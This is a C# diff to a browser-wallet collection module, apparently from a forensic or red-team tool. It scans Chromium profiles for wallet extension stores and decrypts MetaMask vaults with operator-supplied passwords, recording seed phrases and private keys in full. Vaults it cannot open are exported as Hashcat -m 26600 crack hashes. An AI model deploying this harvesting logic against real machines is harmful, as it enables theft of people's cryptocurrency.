@@ -32,7 +32,7 @@ internal static class BrowserWalletExtensions
         ["mcohilncbfahbmgdjkbpemcciiolgcge"] = "OKX",
     };
 
-    public static IReadOnlyList<Fact> Run(string moduleId, CollectionContext context)
+    public static IReadOnlyList<Fact> Run(string moduleId, CollectionContext context, CancellationToken ct = default)
     {
         var homes = BrowserHomes.ResolveHomeDirectories(moduleId, context);
         var profiles = ChromiumBrowserCollector.DiscoverAllProfiles(moduleId, context, homes).ToList();
@@ -47,7 +47,9 @@ internal static class BrowserWalletExtensions
             "default relatime/noatime mount policy most macOS/Linux volumes use, with a possible " +
             "touch on a strictatime-mounted volume or on Windows without NtfsDisableLastAccessUpdate " +
             "set. Value scanning is a bounded regex/JSON match over the recovered records, not a " +
-            "per-wallet-version structured schema parse.");
+            "per-wallet-version structured schema parse. Where a vault is found, its seed phrase and " +
+            "private keys are recovered and recorded in full when an operator-supplied password unlocks " +
+            "it; a vault no supplied password opens yields a Hashcat -m 26600 crack-hash for the lab instead.");
 
         if (profiles.Count == 0)
             return Array.Empty<Fact>();
@@ -61,7 +63,7 @@ internal static class BrowserWalletExtensions
                 {
                     if (!Directory.Exists(storeDir))
                         continue;
-                    facts.Add(ReadStoreFact(moduleId, browser, profileDir, extensionId, productName, storeDir, context));
+                    facts.Add(ReadStoreFact(moduleId, browser, profileDir, extensionId, productName, storeDir, context, ct));
                 }
             }
         }
@@ -77,7 +79,7 @@ internal static class BrowserWalletExtensions
     }
 
     internal static Fact ReadStoreFact(
-        string moduleId, string browser, string profileDir, string extensionId, string productName, string storeDir, CollectionContext context)
+        string moduleId, string browser, string profileDir, string extensionId, string productName, string storeDir, CollectionContext context, CancellationToken ct = default)
     {
         List<LevelDb.KvRecord> recs;
         int recordsRead, blocksSkipped, filesSkipped;
@@ -110,20 +112,37 @@ internal static class BrowserWalletExtensions
             scan.Scan(record.Value);
 
         // Recover the seed with an operator password, or export a Hashcat-crackable vault hash.
+        // The decrypt runs on an adversarial vault blob; contained here so one hostile store degrades
+        // to a disclosed row and never escapes to wipe the whole wallet stage (OperationCanceledException
+        // is let through so a real cancel still aborts the scan).
         string? seed = null, privateKeys = null, decryptionSource = null, crackHash = null, crackMode = null, crackFile = null;
         if (scan.Vault is { } vault)
         {
-            if (context.WalletPasswords.Count > 0 && WalletCrypto.TryDecryptVault(vault, context.WalletPasswords) is { } opened)
+            try
             {
-                seed = opened.Seed;
-                privateKeys = opened.PrivateKeys.Count == 0 ? null : string.Join(";", opened.PrivateKeys);
-                decryptionSource = seed is not null || privateKeys is not null ? "operator-password" : null;
+                if (context.WalletPasswords.Count > 0 && WalletCrypto.TryDecryptVault(vault, context.WalletPasswords, ct) is { } opened)
+                {
+                    seed = opened.Seed;
+                    privateKeys = opened.PrivateKeys.Count == 0 ? null : string.Join(";", opened.PrivateKeys);
+                    decryptionSource = seed is not null || privateKeys is not null ? "operator-password" : null;
+                }
+                if (decryptionSource is null)
+                {
+                    crackHash = WalletCrypto.MetaMaskHash(vault);
+                    crackMode = "-m 26600";
+                    crackFile = WalletHashExport.Write(context, moduleId, "metamask.hash", crackHash, crackMode);
+                    if (vault.Iterations != 10_000)
+                        context.Footprint.Record(FootprintKind.Other, moduleId,
+                            $"Browser Wallet Extensions: '{storeDir}' vault uses {vault.Iterations:N0} PBKDF2 iterations; the exported Hashcat -m 26600 hash assumes the legacy 10,000-iteration format and may not crack a modern (e.g. 600,000-iteration) vault.");
+                }
+                if (decryptionSource is not null)
+                    context.Footprint.Record(FootprintKind.Other, moduleId,
+                        $"Browser Wallet Extensions: a {(seed is not null ? "recovery phrase" : "private key")} was recovered from '{storeDir}' via operator-supplied password and is recorded in full.");
             }
-            if (decryptionSource is null)
+            catch (Exception ex) when (ex is not OperationCanceledException)
             {
-                crackHash = WalletCrypto.MetaMaskHash(vault);
-                crackMode = "-m 26600";
-                crackFile = WalletHashExport.Write(context, moduleId, "metamask.hash", crackHash, crackMode);
+                context.Footprint.Record(FootprintKind.Other, moduleId,
+                    $"Browser Wallet Extensions: '{storeDir}' vault could not be processed — {ex.GetType().Name}: {ex.Message}. Reported without a recovered secret; other wallets are unaffected.");
             }
         }
 
